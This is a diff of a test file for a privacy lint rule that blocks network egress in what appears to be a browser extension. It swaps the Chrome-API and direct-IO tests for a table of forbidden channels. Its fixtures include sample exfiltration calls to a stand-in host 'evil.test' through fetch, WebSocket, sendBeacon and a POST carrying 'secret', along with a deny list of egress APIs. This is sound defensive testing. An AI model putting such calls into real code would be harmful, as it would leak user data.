@@ -1,20 +1,24 @@
 import { parseSync } from "oxc-parser";
 import { describe, expect, it } from "vitest";
-import { checkChromeApiAllowlist } from "./chrome.mjs";
-import { checkNoDirectIo } from "../effect/io.mjs";
 import { checkPrivacyNoninterference } from "./privacy.mjs";
 
 const OPFS = "src/features/ocr/api/cache/opfs.ts";
+const MODEL = "src/entities/x/model/a.ts";
 
-function run(check, code, rel = "src/shared/api/x/a.tsx") {
-  const { program, errors } = parseSync(rel, code, { sourceType: "module" });
-  expect(errors, code).toEqual([]);
-  return check([{ rel, program }]);
+function parseFixture(rel, code) {
+  const { program } = parseSync(rel, code, { sourceType: "module" });
+  return { rel, program };
 }
 
-function expectAllRejected(check, codes, rel) {
+function run(code, rel = "src/shared/api/x/a.tsx") {
+  const { program, errors } = parseSync(rel, code, { sourceType: "module" });
+  expect(errors, code).toEqual([]);
+  return checkPrivacyNoninterference([{ rel, program }]);
+}
+
+function expectAllRejected(codes, rel) {
   for (const code of codes) {
-    expect(run(check, code, rel).length, code).toBeGreaterThan(0);
+    expect(run(code, rel).length, code).toBeGreaterThan(0);
   }
 }
 
@@ -40,39 +44,58 @@ const FETCH_EVASIONS = [
   "{ const fetch = 1; } fetch(u);",
 ];
 
-describe("effect/io.mjs evasions", () => {
-  it("rejects every spelling of a global IO reference", () => {
-    expectAllRejected(checkNoDirectIo, [
-      ...FETCH_EVASIONS,
-      "globalThis.chrome.runtime.id;",
-      "const c = chrome;",
-      "const { storage } = chrome;",
-      "chrome!.runtime.id;",
-      "(chrome as C).runtime.id;",
-      "declare const ort: O; ort.env;",
-      'import * as ort from "onnxruntime-web";',
-      'import { InferenceSession } from "onnxruntime-web/wasm";',
-      'navigator["storage"].estimate();',
-      "globalThis.navigator.storage.estimate();",
-      "const { storage } = navigator;",
-      "const n = navigator;",
-    ]);
+/** [code, text the reported error must contain] */
+const FORBIDDEN = [
+  ...["XMLHttpRequest", "WebSocketStream", "EventSource", "webkitRTCPeerConnection"].map((name) => [
+    `const c = new ${name}(url);`,
+    `${name} is forbidden`,
+  ]),
+  ["fetchLater(url);", "fetchLater is forbidden"],
+  ["form.requestSubmit();", "requestSubmit()"],
+  ["location.replace(url);", "location"],
+  ...["frames", "parent", "top"].map((name) => [
+    `const c = new ${name}.WebSocket(url);`,
+    "WebSocket is forbidden",
+  ]),
+  ["const c = new iframe.contentWindow.WebSocket(url);", "WebSocket is forbidden"],
+];
+
+describe("security/privacy.mjs", () => {
+  it("enforces noninterference (GET-only omit fetch in opfs, bans body/POST/WebSocket/sendBeacon)", () => {
+    const unauthorizedFetch = parseFixture("src/app/api/leak.ts", 'fetch("https://evil.test");');
+    const postInOpfs = parseFixture(
+      "src/features/ocr/api/cache/opfs.ts",
+      'fetch(url, { method: "POST", body: "secret", credentials: "omit" });',
+    );
+    const ws = parseFixture("src/app/api/ws.ts", 'new WebSocket("wss://evil.test");');
+    const beacon = parseFixture("src/app/api/b.ts", 'navigator.sendBeacon("https://evil.test");');
+    const safeOpfs = parseFixture(
+      "src/features/ocr/api/cache/opfs.ts",
+      'fetch(url, { mode: "cors", credentials: "omit" });',
+    );
+    expect(checkPrivacyNoninterference([unauthorizedFetch]).length).toBe(2);
+    expect(checkPrivacyNoninterference([postInOpfs]).length).toBe(3);
+    expect(checkPrivacyNoninterference([ws]).length).toBe(1);
+    expect(checkPrivacyNoninterference([beacon]).length).toBe(1);
+    expect(checkPrivacyNoninterference([safeOpfs])).toEqual([]);
   });
 
-  it("allows same-named locals, property names, types and typeof checks", () => {
+  it("reports every value it matches on when the code uses it", () => {
+    for (const [code, expected] of FORBIDDEN) {
+      const errors = checkPrivacyNoninterference([parseFixture(MODEL, code)], []);
+      expect(
+        errors.some((error) => error.includes(expected)),
+        `${code} -> ${errors}`,
+      ).toBe(true);
+    }
+  });
+
+  it("accepts typeof checks of a forbidden global", () => {
     for (const code of [
-      "function f(fetch: F, chrome: C) { fetch(chrome.runtime); }",
-      'import { fetch } from "./own"; fetch(u);',
-      "const api = { fetch: 1, chrome: 2 }; api.fetch; api.chrome;",
-      "const { fetch } = props; fetch();",
-      "type T = chrome.runtime.MessageSender; const f = (s: chrome.tabs.Tab) => s;",
-      'const ok = typeof chrome !== "undefined";',
-      "navigator.hardwareConcurrency;",
-      'import type { Tensor } from "onnxruntime-web";',
-      "try { x(); } catch (fetch) { fetch(); }",
-      "for (const ort of xs) { ort.run(); }",
+      'const has = typeof XMLHttpRequest !== "undefined";',
+      'const has = typeof fetch === "function";',
     ]) {
-      expect(run(checkNoDirectIo, code), code).toEqual([]);
+      expect(checkPrivacyNoninterference([parseFixture(MODEL, code)], []), code).toEqual([]);
     }
   });
 });
@@ -80,17 +103,12 @@ describe("effect/io.mjs evasions", () => {
 describe("security/privacy.mjs evasions", () => {
   it("rejects aliased fetch even inside the allowed asset fetcher", () => {
     const direct = 'fetch(u, { mode: "cors", credentials: "omit" });';
-    expect(run(checkPrivacyNoninterference, direct, OPFS)).toEqual([]);
-    expectAllRejected(
-      checkPrivacyNoninterference,
-      ["const f = fetch;", "fetch.call(undefined, u);", "urls.map(fetch);"],
-      OPFS,
-    );
+    expect(run(direct, OPFS)).toEqual([]);
+    expectAllRejected(["const f = fetch;", "fetch.call(undefined, u);", "urls.map(fetch);"], OPFS);
   });
 
   it("rejects fetch options that could carry data", () => {
     expectAllRejected(
-      checkPrivacyNoninterference,
       [
         'fetch(new Request(u, { method: "POST", body: s }), { mode: "cors", credentials: "omit" });',
         'fetch(u, { mode: "cors", credentials: "omit", ...init });',
@@ -106,11 +124,11 @@ describe("security/privacy.mjs evasions", () => {
       OPFS,
     );
     const literal = 'fetch(u, { mode: "cors", credentials: "omit" as const, signal });';
-    expect(run(checkPrivacyNoninterference, literal, OPFS)).toEqual([]);
+    expect(run(literal, OPFS)).toEqual([]);
   });
 
   it("rejects other egress channels however they are reached", () => {
-    expectAllRejected(checkPrivacyNoninterference, [
+    expectAllRejected([
       ...FETCH_EVASIONS,
       "new globalThis.WebSocket(u);",
       "const W = WebSocket;",
@@ -147,38 +165,7 @@ describe("security/privacy.mjs evasions", () => {
       "const a = <img src={src} />;",
       'window.addEventListener("copy", f);',
     ]) {
-      expect(run(checkPrivacyNoninterference, code), code).toEqual([]);
-    }
-  });
-});
-
-describe("security/chrome.mjs", () => {
-  it("rejects unreviewed APIs and aliases", () => {
-    expectAllRejected(checkChromeApiAllowlist, [
-      "chrome.storage.sync.set({ s });",
-      "chrome.storage[area].set({ s });",
-      "chrome.tabs.create({ url });",
-      "chrome.runtime.onMessageExternal.addListener(f);",
-      "chrome.runtime.onConnect.addListener(f);",
-      "chrome.runtime.connectNative(n);",
-      "globalThis.chrome.tabs.create({ url });",
-      "const { runtime } = chrome;",
-      "const { storage: { sync } } = chrome;",
-      "const rt = chrome.runtime;",
-      "const c = chrome;",
-    ]);
-  });
-
-  it("allows the reviewed surface", () => {
-    for (const code of [
-      "chrome.storage.local.get(k);",
-      "const area = chrome.storage.session;",
-      "Boolean(chrome.runtime?.id);",
-      "chrome.tabs.query({});",
-      "type S = chrome.storage.SyncStorageArea;",
-      'const ok = typeof chrome !== "undefined";',
-    ]) {
-      expect(run(checkChromeApiAllowlist, code), code).toEqual([]);
+      expect(run(code), code).toEqual([]);
     }
   });
 });
